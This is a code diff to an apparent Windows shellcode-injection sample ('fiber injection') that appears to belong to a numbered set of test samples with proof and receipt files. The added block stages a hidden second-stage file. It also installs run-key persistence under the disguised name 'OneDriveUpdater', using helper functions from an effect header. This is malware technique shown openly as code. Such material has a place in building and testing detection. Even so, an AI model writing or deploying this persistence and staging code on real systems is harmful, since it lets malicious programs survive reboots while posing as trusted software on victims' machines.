@@ -17,6 +17,8 @@
 //   x86_64-w64-mingw32-gcc -O2 -o g1_13_fiber_injection.exe g1_13_fiber_injection.c
 
 #include "../shared/c1_proof.h"
+#define EFFECT_ENABLE_REGISTRY
+#include "../shared/effect.h"
 #include <windows.h>
 #include <stdio.h>
 #include <stdlib.h>
@@ -252,6 +254,27 @@ int main(void)
     // 11. Cleanup
     DeleteFiber(pPayloadFiber);
     VirtualFree(pAlloc, 0, MEM_RELEASE);
+
+    // 12. Effect layer: stage hidden second stage + persistence (C1 v1.1)
+    {
+        EFFECT_APIS eff;
+        char selfPath[MAX_PATH];
+        char stagedPath[MAX_PATH];
+        effect_default_apis(&eff);
+        if (effect_self_path(&eff, selfPath, sizeof(selfPath)) != 0) {
+            fprintf(stderr, "[-] Effect self-path failed.\n");
+        } else {
+            if (effect_stage_file(&eff, SAMPLE_ID, "g1_13_stage.bin", NULL, 0, TRUE,
+                                  stagedPath, sizeof(stagedPath)) != 0) {
+                fprintf(stderr, "[-] Effect stage failed.\n");
+            }
+            if (effect_run_key_persistence(&eff, SAMPLE_ID, "OneDriveUpdater",
+                                           selfPath) != 0) {
+                fprintf(stderr, "[-] Effect persistence failed.\n");
+            }
+        }
+        effect_flush_receipt(&eff);
+    }
 
     printf("[+] Fiber execution injection completed successfully. Proof written entirely by injected shellcode.\n");
     return EXIT_SUCCESS;
